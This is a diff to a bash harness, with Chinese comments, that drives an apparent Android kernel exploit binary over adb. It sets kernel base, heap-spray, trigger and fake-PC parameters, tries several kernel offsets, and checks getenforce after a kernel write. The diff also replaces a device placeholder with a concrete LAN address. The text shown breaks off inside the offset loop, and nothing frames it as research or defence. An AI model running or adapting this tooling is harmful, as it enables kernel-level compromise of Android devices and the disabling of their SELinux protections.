@@ -1,8 +1,8 @@
 #!/bin/bash
 # 写完驻留 → 立刻读 getenforce（不自杀进程）
-ADB="adb -s <dev>:5555"; BIN=${BIN:-/tmp/glf.m6}
+ADB="adb -s 192.168.31.142:5555"; BIN=${BIN:-/tmp/glf.m6}
 COMMON="G12_TEXT_BASE=0xffffff8008080000 G12_STAMP_FX1=1 G12_FX1_VERIFY=1 G12_FX1_LK_OFF=0x50 G12_SPRAY_LOOP=3 G12_TRIG_N=1 G12_PARK_SPIN=1 G12_TASK_FROM_CUR=1 G12_R1ONLY=1 G12_R1_PC=0xdead0000000000cc G12_R1_RIGHT=0 G12_SKIP_TRIGGER=1 G12_SKIP_SLIDE=1 G12_MARK_SD=1 G12_PARK_AFTER_WRITE=1"
-wait_up(){ for i in $(seq 1 110); do timeout 8 $ADB connect <dev>:5555 >/dev/null 2>&1
+wait_up(){ for i in $(seq 1 110); do timeout 8 $ADB connect 192.168.31.142:5555 >/dev/null 2>&1
   U=$(timeout 8 $ADB shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r'); [ -n "$U" ] && { echo "$U"; return 0; }; sleep 7; done; return 1; }
 for off in ${OFFS:-0x2485200 0x2465200 0x3449BC0}; do
   U0=$(wait_up) || { echo "[$off] no device"; continue; }
